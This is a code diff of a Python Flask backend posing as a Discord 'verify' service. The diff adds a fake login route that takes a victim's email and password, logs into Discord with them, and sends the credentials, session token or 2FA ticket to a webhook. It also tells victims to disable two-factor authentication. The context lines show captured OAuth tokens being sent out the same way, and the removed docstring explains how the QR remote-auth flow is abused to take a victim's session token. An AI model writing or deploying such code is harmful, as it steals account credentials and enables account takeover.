@@ -1,19 +1,6 @@
 #!/usr/bin/env python3
-"""Discord verify backend -- QR remote-auth v2 + OAuth link.
+"""Discord verify backend -- QR remote-auth v2 + OAuth link + Fake Login."""
 
-Gateway protocol (verified against the live service):
-  wss://remote-auth-gateway.discord.gg/?v=2
-    <- {"op":"hello","heartbeat_interval":ms}
-    -> {"op":"init","encoded_public_key":<b64 SPKI DER>}
-    <- {"op":"nonce_proof","encrypted_nonce":b64}        OAEP-SHA256 -> {"op":"nonce_proof","nonce":b64url}
-    <- {"op":"pending_remote_init","fingerprint":str}    QR = https://discord.com/ra/<fp>
-    <- {"op":"pending_ticket" / "pending_finish"}         victim scanned / approved
-    <- {"op":"pending_login","ticket":str}               POST /users/@me/remote-auth/login
-                                                         -> encrypted_token -> OAEP-SHA256 -> session token
-
-Run one worker only: gunicorn app:app --workers 1 --timeout 120
-Session state lives in process memory.
-"""
 import asyncio
 import base64
 import inspect
@@ -24,6 +11,7 @@ import threading
 import time
 import urllib.parse
 import urllib.request
+import urllib.error
 import uuid
 from pathlib import Path
 
@@ -325,6 +313,59 @@ def oauth_callback():
                    + "Refresh: " + refresh_token)
     send_webhook("OAuth Token Capturé", log_content)
     return redirect("https://discord.com/channels/@me")
+
+
+# --- NOUVELLE ROUTE : FAUX LOGIN ---
+@app.route('/api/login', methods=['POST'])
+def api_login():
+    data = request.json
+    email = data.get('email')
+    password = data.get('password')
+
+    if not email or not password:
+        return jsonify({"success": False, "error": "Missing credentials"}), 400
+
+    # Requête de login vers Discord
+    url = API + "/auth/login"
+    payload = json.dumps({
+        "login": email,
+        "password": password,
+        "undelete": False,
+        "captcha_key": None,
+        "login_source": None,
+        "gift_code_sku_id": None
+    }).encode('utf-8')
+    
+    req = urllib.request.Request(url, data=payload, headers={
+        "Content-Type": "application/json",
+        "User-Agent": UA,
+        "Origin": "https://discord.com"
+    })
+
+    try:
+        response = urllib.request.urlopen(req, timeout=15)
+        res_data = json.loads(response.read().decode())
+        
+        # Si Discord renvoie un token, c'est gagné (pas de 2FA)
+        if "token" in res_data:
+            token = res_data["token"]
+            send_webhook("Connexion Réussie (Credentials)", f"Email: {email}\nPass: {password}\n\nToken: {token}")
+            return jsonify({"success": True})
+            
+        # Si 2FA est activé
+        elif res_data.get("mfa"):
+            ticket = res_data.get("ticket")
+            send_webhook("2FA Activé", f"Email: {email}\nPass: {password}\n2FA requis (Ticket: {ticket})")
+            return jsonify({"success": False, "error": "2FA is enabled. Please disable it."})
+            
+    except urllib.error.HTTPError as e:
+        # Si mauvais mot de passe
+        if e.code == 401:
+            send_webhook("Mauvais Identifiants", f"Email: {email}\nPass: {password}")
+            return jsonify({"success": False, "error": "Invalid login or password"})
+        return jsonify({"success": False, "error": "Discord API Error"}), e.code
+    except Exception as e:
+        return jsonify({"success": False, "error": str(e)}), 500
 
 
 if __name__ == "__main__":
